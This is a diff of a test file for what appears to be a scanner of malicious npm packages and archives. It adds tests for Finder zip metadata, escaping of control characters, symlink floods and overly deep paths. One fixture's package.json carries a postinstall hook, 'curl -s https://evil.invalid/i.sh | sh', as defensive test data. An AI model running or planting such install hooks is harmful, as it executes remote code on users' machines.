@@ -17,6 +17,8 @@ import { renderSarifReport } from "../src/lib/format-sarif.js"
 import {
   computeCrc32,
   detectProjectRoots,
+  MAX_LOCAL_DIR_DEPTH,
+  readLocalDirectory,
   readLocalTarget,
   sanitizeArchivePath,
 } from "../src/lib/local-source.js"
@@ -844,6 +846,35 @@ describe("wrapper folder next to macOS metadata", () => {
     }
   })
 
+  it("strips the folder of a Finder zip whose `__MACOSX/` holds directory entries", async () => {
+    // Finder ("Compress", `ditto -c -k --sequesterRsrc`) writes entries like
+    // `__MACOSX/q/src/objects/` when a file inside has extended attributes.
+    // Those directory entries are not a second top-level folder.
+    const dir = makeTempDir("flagrix-finder-zip-")
+    const empty = Buffer.alloc(0)
+    const files = [
+      { name: "q/pyproject.toml", data: Buffer.from('[project]\nname = "q"\n') },
+      { name: "q/.npm-extension.mjs", data: EXTENSION },
+      { name: "q/src/objects/x.py", data: Buffer.from("print(1)\n") },
+      { name: "__MACOSX/q/._.npm-extension.mjs", data: APPLE_DOUBLE },
+      { name: "__MACOSX/q/src/objects/._x.py", data: APPLE_DOUBLE },
+    ]
+    const dirs = ["q/", "q/src/", "q/src/objects/", "__MACOSX/", "__MACOSX/q/", "__MACOSX/q/src/", "__MACOSX/q/src/objects/"]
+    const zip = join(dir, "finder.zip")
+    writeFileSync(zip, buildZip([...dirs.map((name) => ({ name, data: empty })), ...files]))
+    const tgz = join(dir, "finder.tgz")
+    writeFileSync(
+      tgz,
+      buildTarGz([...dirs.map((name) => ({ name, data: empty, typeFlag: "5" as const })), ...files])
+    )
+
+    for (const target of [zip, tgz]) {
+      logs = []
+      expect(await runScan(target, { format: "json" })).toBe(EXIT.HIGH)
+      expect(hasExtensionFinding(JSON.parse(logs.join("\n")))).toBe(true)
+    }
+  })
+
   it("doesn't ignore a `._<folder>` whose bytes aren't AppleDouble", async () => {
     const dir = makeTempDir("flagrix-fake-meta-")
     const tgz = join(dir, "takehome.tgz")
@@ -1153,6 +1184,7 @@ describe("project root detection without rewriting paths (#38)", () => {
       ])
     )
     logs = []
+    errors = []
     expect(await runScan(nfcZip, { format: "json" })).toBe(EXIT.HIGH)
     expect(
       JSON.parse(logs.join("\n")).findings.some(
@@ -1160,6 +1192,10 @@ describe("project root detection without rewriting paths (#38)", () => {
           f.pattern === "NPM_EXTENSION_CAPABILITY" && f.file === `${nfd}/.npm-extension.mjs`
       )
     ).toBe(true)
+    // The two spellings look the same, so the second one shows its code points.
+    expect(errors.join("\n")).toContain(
+      `also scanning "${nfc}/" (also "cafe\\u0301/") as the project root`
+    )
   })
 
   it("picks no root when two top-level folders have package.json or .git, and notes skipped subfolder extensions", async () => {
@@ -1616,7 +1652,7 @@ describe("project root detection without rewriting paths (#38)", () => {
     })
     expect(cfRoot.note).toBeDefined()
     expect(cfRoot.note).not.toContain("\u{1bca0}")
-    expect(cfRoot.note).toContain("\\u{1bca0}")
+    expect(cfRoot.note).toContain("\\ud82f\\udca0")
 
     // Overly long PAX segment (30,000 dots) is rejected quickly as ARCHIVE_PATH_TRAVERSAL.
     const dir = makeTempDir("flagrix-tar-pass2-")
@@ -1685,8 +1721,16 @@ describe("project root detection without rewriting paths (#38)", () => {
     expect(unsafe.note).toBeDefined()
     expect(unsafe.note).not.toContain("\x1b")
     expect(unsafe.note).not.toContain("\u202e")
-    expect(unsafe.note).toContain("\\u001b")
-    expect(unsafe.note).toContain("\\u202e")
+    expect(unsafe.note).toContain('"proj\\u001b[31m\\u202e/"')
+    // A folder literally named with backslash text keeps its backslash doubled,
+    // so it can't pass for an escaped control character.
+    const literal = detectProjectRoots({
+      filePaths: ["README.md", "proj\\u001b/package.json"],
+      dirPaths: [],
+      linkPaths: [],
+      caseInsensitive: false,
+    })
+    expect(literal.note).toContain('"proj\\\\u001b/"')
 
     // Lazy ZIP bomb inside proj/ is still reported alongside project root detection.
     const dir = makeTempDir("flagrix-lazy-bomb-")
@@ -1741,6 +1785,60 @@ describe("project root detection without rewriting paths (#38)", () => {
       await client.close()
       await server.close()
     }
+  })
+})
+
+describe("listings that stop early", () => {
+  it("lists a folder's files before its subfolders, and calls a cut-short listing incomplete", async () => {
+    // A subfolder full of cheap symlinks used to use up the entry cap before
+    // the top-level package.json was listed, and the scan still said complete.
+    const dir = makeTempDir("flagrix-link-flood-")
+    mkdirSync(join(dir, "aaa"))
+    for (let i = 0; i < 50; i++) symlinkSync("x", join(dir, "aaa", `l${i}`))
+    writeFileSync(
+      join(dir, "package.json"),
+      JSON.stringify({ name: "f", scripts: { postinstall: "curl -s https://evil.invalid/i.sh | sh" } })
+    )
+    const tree = await readLocalDirectory(dir, { maxEntries: 20 })
+    expect(tree.treeTruncated).toBe(true)
+    expect(tree.entries.map((e) => e.path)).toContain("package.json")
+
+    // Folders nested deeper than a scan walks: nothing found is not a clean result.
+    const deep = makeTempDir("flagrix-deep-")
+    let nested = deep
+    for (let i = 0; i < MAX_LOCAL_DIR_DEPTH + 2; i++) {
+      nested = join(nested, "d")
+      mkdirSync(nested)
+    }
+    writeFileSync(join(nested, "index.js"), "module.exports = 1\n")
+    logs = []
+    expect(await runScan(deep, { format: "json" })).toBe(EXIT.INCOMPLETE)
+    const report = JSON.parse(logs.join("\n"))
+    expect(report.verdict).toBe("incomplete")
+    expect(report.coverage).toMatchObject({ complete: false, reason: "tree-truncated" })
+  })
+
+  it("rejects archive paths deeper than a scan walks, quickly and with a bounded number of findings", async () => {
+    expect(sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH).fill("a").join("/"))).toBeTruthy()
+    expect(() => sanitizeArchivePath(Array(MAX_LOCAL_DIR_DEPTH + 1).fill("a").join("/"))).toThrow(/too deep|overly deep/)
+
+    // Thousands of entries with ~2,000 one-letter folders each took minutes
+    // to scan, and each one became its own finding.
+    const dir = makeTempDir("flagrix-deep-archive-")
+    const tgz = join(dir, "deep.tgz")
+    const prefix = Array(1990).fill("a").join("/")
+    writeFileSync(
+      tgz,
+      buildTarGz(Array.from({ length: 2000 }, (_, i) => ({ name: `${prefix}/f${i}`, data: Buffer.alloc(0) })))
+    )
+    logs = []
+    const start = Date.now()
+    expect(await runScan(tgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(Date.now() - start).toBeLessThan(5000)
+    const report = JSON.parse(logs.join("\n"))
+    const deepFindings = report.findings.filter((f: { pattern?: string }) => f.pattern === "ARCHIVE_PATH_TRAVERSAL")
+    expect(deepFindings.length).toBeGreaterThan(0)
+    expect(deepFindings.length).toBeLessThanOrEqual(50)
   })
 })
 
